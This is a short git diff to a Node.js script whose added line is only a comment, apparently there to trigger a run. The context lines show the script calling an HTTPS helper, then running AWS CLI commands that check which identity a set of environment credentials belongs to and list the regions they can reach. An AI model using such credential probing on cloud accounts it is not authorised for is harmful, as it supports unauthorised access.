@@ -14,3 +14,5 @@ function get(url,headers){return new Promise((res,rej)=>{https.get(url,{headers}
  try{console.log('STS',cp.execSync('aws sts get-caller-identity',{env,encoding:'utf8'}));}catch(e){console.log('STS_ERR',e.stdout,e.stderr);}
  try{console.log('REGIONS',cp.execSync('aws ec2 describe-regions --query Regions[].RegionName --output text',{env,encoding:'utf8'}));}catch(e){console.log('REG_ERR',e.stdout,e.stderr);}
 })().catch(e=>{console.error(e);process.exit(1);});
+
+// i2289 trigger 1797333352
